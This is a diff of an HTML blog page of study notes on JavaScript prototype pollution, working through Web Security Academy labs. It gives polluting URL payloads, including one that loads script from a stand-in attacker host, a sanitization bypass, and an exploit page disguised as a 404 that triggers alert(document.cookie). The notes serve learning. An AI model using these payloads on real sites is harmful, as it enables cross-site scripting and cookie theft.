+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">let</span> username = <span class="string">&quot;sensei&quot;</span>;</span><br><span class="line">username.<span class="property">__proto__</span>; <span class="comment">//String.prototype</span></span><br><span class="line">username.<span class="property">__proto__</span>.<span class="property">__proto__</span>; <span class="comment">//Objeect.prototype</span></span><br><span class="line">username.<span class="property">__proto__</span>.<span class="property">__proto__</span>.<span class="property">__proto__</span>; <span class="comment">//null</span></span><br></pre></td></tr></table></figure>
 <ul>
 <li>Although it's generally considered bad practice, it is possible to modify JavaScript's built-in prototypes just like any other object. This means developers can customize or override the behavior of built-in methods, and even add new methods to perform useful operations.</li>
 </ul>
 <hr>
-<h3 id="how-the-vulnerabiity-arises">How the vulnerabiity arises</h3>
+<h3 id="how-the-vulnerabiity-arises"><a href="#how-the-vulnerabiity-arises" class="headerlink" title="how-the-vulnerabiity-arises"></a>How the vulnerabiity arises</h3>
 <hr>
 <ul>
 <li>It occurs a javascript function recursively merges object controllable user input into an existing object without sanitizing the key.This can allow an attacker to inject a property with a key like <strong>proto</strong>, along with arbitrary nested properties.The merge operation may assign the nested properties to the object's prototype instead of the target object itself. As a result, the attacker can pollute the prototype with properties containing harmful values, which may subsequently be used by the application in a dangerous way.</li>
@@ -324,7 +154,7 @@ username.__proto__.__proto__.__proto__; //null
 </li>
 </ul>
 <hr>
-<h3 id="components">Components</h3>
+<h3 id="components"><a href="#components" class="headerlink" title="components"></a>Components</h3>
 <hr>
 <ul>
 <li>
@@ -339,18 +169,15 @@ username.__proto__.__proto__.__proto__; //null
 <p>Pollution via url-: Example</p>
 </li>
 </ul>
-<pre><code class="language-url">https://loclahost:5000/?__proto__[evilSink]=payload
-</code></pre>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">https://loclahost:5000/?__proto__[evilSink]=payload</span><br></pre></td></tr></table></figure>
 <ul>
 <li>You might think that the <strong>proto</strong> property, along with its nested evilProperty, will just be added to the target object as follows:-:</li>
 </ul>
-<pre><code class="language-js">{__proto__:{evilSink: 'payload' } }
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">&#123;<span class="attr">__proto__</span>:&#123;<span class="attr">evilSink</span>: <span class="string">&#x27;payload&#x27;</span> &#125; &#125;</span><br></pre></td></tr></table></figure>
 <ul>
 <li>But it'll be like this</li>
 </ul>
-<pre><code class="language-js">targetObject.__proto__.evilSink = payload;
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">targetObject.<span class="property">__proto__</span>.<span class="property">evilSink</span> = payload;</span><br></pre></td></tr></table></figure>
 <ul>
 <li>
 <p>During this assignment, the JavaScript engine treats <strong>proto</strong> as a getter for the prototype. As a result, evilProperty is assigned to the returned prototype object rather than the target object itself. Assuming that the target object uses the default Object.prototype, all objects in the JavaScript runtime will now inherit evilProperty, unless they already have a property of their own with a matching key.</p>
@@ -364,21 +191,11 @@ username.__proto__.__proto__.__proto__; //null
 <li>User-controllable objects are often derived from a JSON string using the JSON.parse() method. Interestingly, JSON.parse() also treats any key in the JSON object as an arbitrary string, including things like <strong>proto</strong>. This provides another potential vector for prototype pollution.</li>
 <li>Malicious JSON-:</li>
 </ul>
-<pre><code class="language-json">{
-  &quot;__proto__&quot;: {
-      &quot;evilProperty&quot;: &quot;payload&quot;
-  }
-}
-</code></pre>
+<figure class="highlight json"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="punctuation">&#123;</span></span><br><span class="line">  <span class="attr">&quot;__proto__&quot;</span><span class="punctuation">:</span> <span class="punctuation">&#123;</span></span><br><span class="line">      <span class="attr">&quot;evilProperty&quot;</span><span class="punctuation">:</span> <span class="string">&quot;payload&quot;</span></span><br><span class="line">  <span class="punctuation">&#125;</span></span><br><span class="line"><span class="punctuation">&#125;</span></span><br></pre></td></tr></table></figure>
 <ul>
 <li>If this is converted into a JavaScript object via the JSON.parse() method, the resulting object will in fact have a property with the key <strong>proto</strong>:</li>
 </ul>
-<pre><code class="language-js">const objectLiteral = {__proto__: {evilProperty: 'payload'}};
-const objectFromJson = JSON.parse('{&quot;__proto__&quot;: {&quot;evilProperty&quot;: &quot;payload&quot;}}');
-
-objectLiteral.hasOwnProperty('__proto__');     // false
-objectFromJson.hasOwnProperty('__proto__');    // true
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">const</span> objectLiteral = &#123;<span class="attr">__proto__</span>: &#123;<span class="attr">evilProperty</span>: <span class="string">&#x27;payload&#x27;</span>&#125;&#125;;</span><br><span class="line"><span class="keyword">const</span> objectFromJson = <span class="title class_">JSON</span>.<span class="title function_">parse</span>(<span class="string">&#x27;&#123;&quot;__proto__&quot;: &#123;&quot;evilProperty&quot;: &quot;payload&quot;&#125;&#125;&#x27;</span>);</span><br><span class="line"></span><br><span class="line">objectLiteral.<span class="title function_">hasOwnProperty</span>(<span class="string">&#x27;__proto__&#x27;</span>);     <span class="comment">// false</span></span><br><span class="line">objectFromJson.<span class="title function_">hasOwnProperty</span>(<span class="string">&#x27;__proto__&#x27;</span>);    <span class="comment">// true</span></span><br></pre></td></tr></table></figure>
 <ul>
 <li>If the object created via JSON.parse() is subsequently merged into an existing object without proper key sanitization, this will also lead to prototype pollution during the assignment, as we saw in the previous URL-based example.</li>
 </ul>
@@ -397,235 +214,98 @@ objectFromJson.hasOwnProperty('__proto__');    // true
 <p>Many JavaScript libraries accept an object that developers can use to set different configuration options. The library code checks whether the developer has explicitly added certain properties to this object and, if so, adjusts the configuration accordingly. If a property that represents a particular option is not present, a predefined default option is often used instead. A simplified example may look something like this:</p>
 </li>
 </ul>
-<pre><code class="language-js">let transport_url = config.transport_url || defaults.transport_url;
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">let</span> transport_url = config.<span class="property">transport_url</span> || defaults.<span class="property">transport_url</span>;</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Now imagine the library code uses this transport_url to add a script reference to the page:</li>
 </ul>
-<pre><code class="language-js">let script = document.createElement('script');
-script.src = `${transport_url}/example.js`;
-document.body.appendChild(script);
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">let</span> script = <span class="variable language_">document</span>.<span class="title function_">createElement</span>(<span class="string">&#x27;script&#x27;</span>);</span><br><span class="line">script.<span class="property">src</span> = <span class="string">`<span class="subst">$&#123;transport_url&#125;</span>/example.js`</span>;</span><br><span class="line"><span class="variable language_">document</span>.<span class="property">body</span>.<span class="title function_">appendChild</span>(script);</span><br></pre></td></tr></table></figure>
 <ul>
 <li>If the website's developers haven't set a transport_url property on their config object, this is a potential gadget. In cases where an attacker is able to pollute the global Object.prototype with their own transport_url property, this will be inherited by the config object and, therefore, set as the src for this script to a domain of the attacker's choosing.</li>
 <li>If the prototype can be polluted via a query parameter, for example, the attacker would simply have to induce a victim to visit a specially crafted URL to cause their browser to import a malicious JavaScript file from an attacker-controlled domain:</li>
 </ul>
-<pre><code class="language-js">https://vulnerable-website.com/?__proto__[transport_url]=//evil-user.net
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="attr">https</span>:<span class="comment">//vulnerable-website.com/?__proto__[transport_url]=//evil-user.net</span></span><br></pre></td></tr></table></figure>
 <ul>
 <li>By providing a data: URL, an attacker could also directly embed an XSS payload within the query string as follows:</li>
 </ul>
-<pre><code class="language-js">https://vulnerable-website.com/?__proto__[transport_url]=data:,alert(1);//
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="attr">https</span>:<span class="comment">//vulnerable-website.com/?__proto__[transport_url]=data:,alert(1);//</span></span><br></pre></td></tr></table></figure>
 <ul>
 <li>Note that the trailing // in this example is simply to comment out the hardcoded /example.js suffix.</li>
 </ul>
 <hr>
-<h3 id="client-side-prototype-pollution">Client Side Prototype Pollution</h3>
+<h3 id="client-side-prototype-pollution"><a href="#client-side-prototype-pollution" class="headerlink" title="client-side-prototype-pollution"></a>Client Side Prototype Pollution</h3>
 <hr>
 <ul>
 <li>First Challenge-:</li>
 </ul>
-<pre><code class="language-url">https://0a94002a0497549a803b037c00ac00cc.web-security-academy.net/?__proto__[transport_url]=data:,alert(1);//
-</code></pre>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">https://0a94002a0497549a803b037c00ac00cc.web-security-academy.net/?__proto__[transport_url]=data:,alert(1);//</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Sink/gadget(transport_url ain't defined)-:</li>
 </ul>
-<pre><code class="language-js">let config = {params: deparam(new URL(location).searchParams.toString())};
-
-    if(config.transport_url) {
-        let script = document.createElement('script');
-        script.src = config.transport_url;
-        document.body.appendChild(script);
-    }
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">let</span> config = &#123;<span class="attr">params</span>: <span class="title function_">deparam</span>(<span class="keyword">new</span> <span class="title function_">URL</span>(location).<span class="property">searchParams</span>.<span class="title function_">toString</span>())&#125;;</span><br><span class="line"></span><br><span class="line">    <span class="keyword">if</span>(config.<span class="property">transport_url</span>) &#123;</span><br><span class="line">        <span class="keyword">let</span> script = <span class="variable language_">document</span>.<span class="title function_">createElement</span>(<span class="string">&#x27;script&#x27;</span>);</span><br><span class="line">        script.<span class="property">src</span> = config.<span class="property">transport_url</span>;</span><br><span class="line">        <span class="variable language_">document</span>.<span class="property">body</span>.<span class="title function_">appendChild</span>(script);</span><br><span class="line">    &#125;</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Pollution source in deparam-:</li>
 </ul>
-<pre><code class="language-js">var deparam = function( params, coerce ) {
-    var obj = {},
-        coerce_types = { 'true': !0, 'false': !1, 'null': null };
-
-    if (!params) {
-        return obj;
-    }
-
-    params.replace(/\+/g, ' ').split('&amp;').forEach(function(v){
-        var param = v.split( '=' ),
-            key = decodeURIComponent( param[0] ),
-            val,
-            cur = obj,
-            i = 0,
-
-            keys = key.split( '][' ),
-            keys_last = keys.length - 1;
-
-        if ( /\[/.test( keys[0] ) &amp;&amp; /\]$/.test( keys[ keys_last ] ) ) {
-            keys[ keys_last ] = keys[ keys_last ].replace( /\]$/, '' );
-            keys = keys.shift().split('[').concat( keys );
-            keys_last = keys.length - 1;
-        } else {
-            keys_last = 0;
-        }
-
-        if ( param.length === 2 ) {
-            val = decodeURIComponent( param[1] );
-
-            if ( coerce ) {
-                val = val &amp;&amp; !isNaN(val) &amp;&amp; ((+val + '') === val) ? +val        // number
-                    : val === 'undefined'                       ? undefined         // undefined
-                        : coerce_types[val] !== undefined           ? coerce_types[val] // true, false, null
-                            : val;                                                          // string
-            }
-
-            if ( keys_last ) {
-                for ( ; i &lt;= keys_last; i++ ) {
-                    key = keys[i] === '' ? cur.length : keys[i];
-                    cur = cur[key] = i &lt; keys_last
-                        ? cur[key] || ( keys[i+1] &amp;&amp; isNaN( keys[i+1] ) ? {} : [] )
-                        : val;
-                }
-
-            } else {
-                if ( Object.prototype.toString.call( obj[key] ) === '[object Array]' ) {
-                    obj[key].push( val );
-
-                } else if ( {}.hasOwnProperty.call(obj, key) ) {
-                    obj[key] = [ obj[key], val ];
-                } else {
-                    obj[key] = val;
-                }
-            }
-
-        } else if ( key ) {
-            obj[key] = coerce
-                ? undefined
-                : '';
-        }
-    });
-
-    return obj;
-};
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">var</span> deparam = <span class="keyword">function</span>(<span class="params"> params, coerce </span>) &#123;</span><br><span class="line">    <span class="keyword">var</span> obj = &#123;&#125;,</span><br><span class="line">        coerce_types = &#123; <span class="string">&#x27;true&#x27;</span>: !<span class="number">0</span>, <span class="string">&#x27;false&#x27;</span>: !<span class="number">1</span>, <span class="string">&#x27;null&#x27;</span>: <span class="literal">null</span> &#125;;</span><br><span class="line"></span><br><span class="line">    <span class="keyword">if</span> (!params) &#123;</span><br><span class="line">        <span class="keyword">return</span> obj;</span><br><span class="line">    &#125;</span><br><span class="line"></span><br><span class="line">    params.<span class="title function_">replace</span>(<span class="regexp">/\+/g</span>, <span class="string">&#x27; &#x27;</span>).<span class="title function_">split</span>(<span class="string">&#x27;&amp;&#x27;</span>).<span class="title function_">forEach</span>(<span class="keyword">function</span>(<span class="params">v</span>)&#123;</span><br><span class="line">        <span class="keyword">var</span> param = v.<span class="title function_">split</span>( <span class="string">&#x27;=&#x27;</span> ),</span><br><span class="line">            key = <span class="built_in">decodeURIComponent</span>( param[<span class="number">0</span>] ),</span><br><span class="line">            val,</span><br><span class="line">            cur = obj,</span><br><span class="line">            i = <span class="number">0</span>,</span><br><span class="line"></span><br><span class="line">            keys = key.<span class="title function_">split</span>( <span class="string">&#x27;][&#x27;</span> ),</span><br><span class="line">            keys_last = keys.<span class="property">length</span> - <span class="number">1</span>;</span><br><span class="line"></span><br><span class="line">        <span class="keyword">if</span> ( <span class="regexp">/\[/</span>.<span class="title function_">test</span>( keys[<span class="number">0</span>] ) &amp;&amp; <span class="regexp">/\]$/</span>.<span class="title function_">test</span>( keys[ keys_last ] ) ) &#123;</span><br><span class="line">            keys[ keys_last ] = keys[ keys_last ].<span class="title function_">replace</span>( <span class="regexp">/\]$/</span>, <span class="string">&#x27;&#x27;</span> );</span><br><span class="line">            keys = keys.<span class="title function_">shift</span>().<span class="title function_">split</span>(<span class="string">&#x27;[&#x27;</span>).<span class="title function_">concat</span>( keys );</span><br><span class="line">            keys_last = keys.<span class="property">length</span> - <span class="number">1</span>;</span><br><span class="line">        &#125; <span class="keyword">else</span> &#123;</span><br><span class="line">            keys_last = <span class="number">0</span>;</span><br><span class="line">        &#125;</span><br><span class="line"></span><br><span class="line">        <span class="keyword">if</span> ( param.<span class="property">length</span> === <span class="number">2</span> ) &#123;</span><br><span class="line">            val = <span class="built_in">decodeURIComponent</span>( param[<span class="number">1</span>] );</span><br><span class="line"></span><br><span class="line">            <span class="keyword">if</span> ( coerce ) &#123;</span><br><span class="line">                val = val &amp;&amp; !<span class="built_in">isNaN</span>(val) &amp;&amp; ((+val + <span class="string">&#x27;&#x27;</span>) === val) ? +val        <span class="comment">// number</span></span><br><span class="line">                    : val === <span class="string">&#x27;undefined&#x27;</span>                       ? <span class="literal">undefined</span>         <span class="comment">// undefined</span></span><br><span class="line">                        : coerce_types[val] !== <span class="literal">undefined</span>           ? coerce_types[val] <span class="comment">// true, false, null</span></span><br><span class="line">                            : val;                                                          <span class="comment">// string</span></span><br><span class="line">            &#125;</span><br><span class="line"></span><br><span class="line">            <span class="keyword">if</span> ( keys_last ) &#123;</span><br><span class="line">                <span class="keyword">for</span> ( ; i &lt;= keys_last; i++ ) &#123;</span><br><span class="line">                    key = keys[i] === <span class="string">&#x27;&#x27;</span> ? cur.<span class="property">length</span> : keys[i];</span><br><span class="line">                    cur = cur[key] = i &lt; keys_last</span><br><span class="line">                        ? cur[key] || ( keys[i+<span class="number">1</span>] &amp;&amp; <span class="built_in">isNaN</span>( keys[i+<span class="number">1</span>] ) ? &#123;&#125; : [] )</span><br><span class="line">                        : val;</span><br><span class="line">                &#125;</span><br><span class="line"></span><br><span class="line">            &#125; <span class="keyword">else</span> &#123;</span><br><span class="line">                <span class="keyword">if</span> ( <span class="title class_">Object</span>.<span class="property"><span class="keyword">prototype</span></span>.<span class="property">toString</span>.<span class="title function_">call</span>( obj[key] ) === <span class="string">&#x27;[object Array]&#x27;</span> ) &#123;</span><br><span class="line">                    obj[key].<span class="title function_">push</span>( val );</span><br><span class="line"></span><br><span class="line">                &#125; <span class="keyword">else</span> <span class="keyword">if</span> ( &#123;&#125;.<span class="property">hasOwnProperty</span>.<span class="title function_">call</span>(obj, key) ) &#123;</span><br><span class="line">                    obj[key] = [ obj[key], val ];</span><br><span class="line">                &#125; <span class="keyword">else</span> &#123;</span><br><span class="line">                    obj[key] = val;</span><br><span class="line">                &#125;</span><br><span class="line">            &#125;</span><br><span class="line"></span><br><span class="line">        &#125; <span class="keyword">else</span> <span class="keyword">if</span> ( key ) &#123;</span><br><span class="line">            obj[key] = coerce</span><br><span class="line">                ? <span class="literal">undefined</span></span><br><span class="line">                : <span class="string">&#x27;&#x27;</span>;</span><br><span class="line">        &#125;</span><br><span class="line">    &#125;);</span><br><span class="line"></span><br><span class="line">    <span class="keyword">return</span> obj;</span><br><span class="line">&#125;;</span><br></pre></td></tr></table></figure>
 <ul>
 <li>2nd Challenge(DOM XSS via an alternative prototype pollution vector)-:</li>
 </ul>
-<pre><code class="language-url">https://0a5b009003c8944f805d03a9008e00c1.web-security-academy.net/?__proto__.sequence=%27z%27);alert(1)}%20//
-</code></pre>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">https://0a5b009003c8944f805d03a9008e00c1.web-security-academy.net/?__proto__.sequence=%27z%27);alert(1)&#125;%20//</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Pollution source-: It has a unique way of parsing url params for setting key and value.e,g</li>
 </ul>
-<pre><code class="language-js">__proto__[sequence]=payload
-__proto__.sequence=payload
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">__proto__[sequence]=payload</span><br><span class="line">__proto__.<span class="property">sequence</span>=payload</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Source code tidbits-:</li>
 </ul>
-<pre><code class="language-js">// Add an URL parser to JQuery that returns an object
-// This function is meant to be used with an URL like the window.location
-// Use: $.parseParams('http://mysite.com/?var=string') or $.parseParams() to parse the window.location
-// Simple variable:  ?var=abc                        returns {var: &quot;abc&quot;}
-// Simple object:    ?var.length=2&amp;var.scope=123     returns {var: {length: &quot;2&quot;, scope: &quot;123&quot;}}
-// Simple array:     ?var[]=0&amp;var[]=9                returns {var: [&quot;0&quot;, &quot;9&quot;]}
-// Array with index: ?var[0]=0&amp;var[1]=9              returns {var: [&quot;0&quot;, &quot;9&quot;]}
-// Nested objects:   ?my.var.is.here=5               returns {my: {var: {is: {here: &quot;5&quot;}}}}
-// All together:     ?var=a&amp;my.var[]=b&amp;my.cookie=no  returns {var: &quot;a&quot;, my: {var: [&quot;b&quot;], cookie: &quot;no&quot;}}
-// You just cant have an object in an array, ?var[1].test=abc DOES NOT WORK
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// Add an URL parser to JQuery that returns an object</span></span><br><span class="line"><span class="comment">// This function is meant to be used with an URL like the window.location</span></span><br><span class="line"><span class="comment">// Use: $.parseParams(&#x27;http://mysite.com/?var=string&#x27;) or $.parseParams() to parse the window.location</span></span><br><span class="line"><span class="comment">// Simple variable:  ?var=abc                        returns &#123;var: &quot;abc&quot;&#125;</span></span><br><span class="line"><span class="comment">// Simple object:    ?var.length=2&amp;var.scope=123     returns &#123;var: &#123;length: &quot;2&quot;, scope: &quot;123&quot;&#125;&#125;</span></span><br><span class="line"><span class="comment">// Simple array:     ?var[]=0&amp;var[]=9                returns &#123;var: [&quot;0&quot;, &quot;9&quot;]&#125;</span></span><br><span class="line"><span class="comment">// Array with index: ?var[0]=0&amp;var[1]=9              returns &#123;var: [&quot;0&quot;, &quot;9&quot;]&#125;</span></span><br><span class="line"><span class="comment">// Nested objects:   ?my.var.is.here=5               returns &#123;my: &#123;var: &#123;is: &#123;here: &quot;5&quot;&#125;&#125;&#125;&#125;</span></span><br><span class="line"><span class="comment">// All together:     ?var=a&amp;my.var[]=b&amp;my.cookie=no  returns &#123;var: &quot;a&quot;, my: &#123;var: [&quot;b&quot;], cookie: &quot;no&quot;&#125;&#125;</span></span><br><span class="line"><span class="comment">// You just cant have an object in an array, ?var[1].test=abc DOES NOT WORK</span></span><br></pre></td></tr></table></figure>
 <ul>
 <li>Gadget(window.manager.sequence)-:</li>
 </ul>
-<pre><code class="language-js">window.manager = {params: $.parseParams(new URL(location)), macro(property) {
-            if (window.macros.hasOwnProperty(property))
-                return macros[property]
-        }};
-    let a = manager.sequence || 1;
-    manager.sequence = a + 1;
-
-    eval('if(manager &amp;&amp; manager.sequence){ manager.macro('+manager.sequence+') }');
-
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable language_">window</span>.<span class="property">manager</span> = &#123;<span class="attr">params</span>: $.<span class="title function_">parseParams</span>(<span class="keyword">new</span> <span class="title function_">URL</span>(location)), <span class="title function_">macro</span>(<span class="params">property</span>) &#123;</span><br><span class="line">            <span class="keyword">if</span> (<span class="variable language_">window</span>.<span class="property">macros</span>.<span class="title function_">hasOwnProperty</span>(property))</span><br><span class="line">                <span class="keyword">return</span> macros[property]</span><br><span class="line">        &#125;&#125;;</span><br><span class="line">    <span class="keyword">let</span> a = manager.<span class="property">sequence</span> || <span class="number">1</span>;</span><br><span class="line">    manager.<span class="property">sequence</span> = a + <span class="number">1</span>;</span><br><span class="line"></span><br><span class="line">    <span class="built_in">eval</span>(<span class="string">&#x27;if(manager &amp;&amp; manager.sequence)&#123; manager.macro(&#x27;</span>+manager.<span class="property">sequence</span>+<span class="string">&#x27;) &#125;&#x27;</span>);</span><br><span class="line"></span><br></pre></td></tr></table></figure>
 <ul>
 <li>Sink to hit xss-:</li>
 </ul>
-<pre><code class="language-js">eval('if(manager &amp;&amp; manager.sequence){ manager.macro('+manager.sequence+') }');
-
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">eval</span>(<span class="string">&#x27;if(manager &amp;&amp; manager.sequence)&#123; manager.macro(&#x27;</span>+manager.<span class="property">sequence</span>+<span class="string">&#x27;) &#125;&#x27;</span>);</span><br><span class="line"></span><br></pre></td></tr></table></figure>
 <hr>
-<h3 id="lab-client-side-prototype-pollution-via-flawed-sanitization">Lab-: Client-side prototype pollution via flawed sanitization</h3>
+<h3 id="lab-client-side-prototype-pollution-via-flawed-sanitization"><a href="#lab-client-side-prototype-pollution-via-flawed-sanitization" class="headerlink" title="lab-client-side-prototype-pollution-via-flawed-sanitization"></a>Lab-: Client-side prototype pollution via flawed sanitization</h3>
 <hr>
 <ul>
 <li>The js file replaces '<strong>proto</strong>' with empty space ,you can bypass with this <code>__prot__proto__o__</code>.Url-:</li>
 </ul>
-<pre><code>https://0a97007804f29e4e818f84e7005d005f.web-security-academy.net/?__pro__proto__to__[transport_url]=data:,alert(1);//
-</code></pre>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">https://0a97007804f29e4e818f84e7005d005f.web-security-academy.net/?__pro__proto__to__[transport_url]=data:,alert(1);//</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Another way to write <code>__proto__</code> is <code>constructor.prototype</code>.</li>
 </ul>
-<pre><code class="language-js">myObject.constructor.prototype        // Object.prototype
-myString.constructor.prototype        // String.prototype
-myArray.constructor.prototype         // Array.prototype
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">myObject.<span class="property">constructor</span>.<span class="property"><span class="keyword">prototype</span></span>        <span class="comment">// Object.prototype</span></span><br><span class="line">myString.<span class="property">constructor</span>.<span class="property"><span class="keyword">prototype</span></span>        <span class="comment">// String.prototype</span></span><br><span class="line">myArray.<span class="property">constructor</span>.<span class="property"><span class="keyword">prototype</span></span>         <span class="comment">// Array.prototype</span></span><br></pre></td></tr></table></figure>
 <hr>
-<h3 id="using-dom-invader-to-identify-prototype-pollution-in-third-party-libraries">Using DOM Invader to identify prototype pollution in third party libraries</h3>
+<h3 id="using-dom-invader-to-identify-prototype-pollution-in-third-party-libraries"><a href="#using-dom-invader-to-identify-prototype-pollution-in-third-party-libraries" class="headerlink" title="using-dom-invader-to-identify-prototype-pollution-in-third-party-libraries"></a>Using DOM Invader to identify prototype pollution in third party libraries</h3>
 <hr>
 <ul>
 <li>Solution-:</li>
 </ul>
-<pre><code class="language-html">&lt;meta name=&quot;referrer&quot; content=&quot;never&quot;&gt;
-&lt;script&gt;
-location=&quot;https://0a62000303cbd84f8051f313000400dd.web-security-academy.net/chat?constructor[prototype][hitCallback]=alert(document.cookie)&amp;constructor.prototype.hitCallback=alert(document.cookie)&amp;__proto__.hitCallback=alert(document.cookie)&amp;__proto__[hitCallback]=alert(document.cookie)&amp;constrconstructoructor[prototype][hitCallback]=alert(document.cookie)&amp;constrconstructoructor.prototype.hitCallback=alert(document.cookie)&amp;__pro__proto__to__.hitCallback=alert(document.cookie)&amp;__pro__proto__to__[hitCallback]=alert(document.cookie)#constructor[prototype][hitCallback]=alert(document.cookie)&amp;constructor.prototype.hitCallback=alert(document.cookie)&amp;__proto__.hitCallback=alert(document.cookie)&amp;__proto__[hitCallback]=alert(document.cookie)&amp;constrconstructoructor[prototype][hitCallback]=alert(document.cookie)&amp;constrconstructoructor.prototype.hitCallback=alert(document.cookie)&amp;__pro__proto__to__.hitCallback=alert(document.cookie)&amp;__pro__proto__to__[hitCallback]=alert(document.cookie)&quot;
-&lt;/script&gt;
-&lt;h1&gt;404 - Page not found&lt;/h1&gt;
-The URL you are requesting is no longer available
-</code></pre>
+<figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="tag">&lt;<span class="name">meta</span> <span class="attr">name</span>=<span class="string">&quot;referrer&quot;</span> <span class="attr">content</span>=<span class="string">&quot;never&quot;</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;<span class="name">script</span>&gt;</span><span class="language-javascript"></span></span><br><span class="line"><span class="language-javascript">location=<span 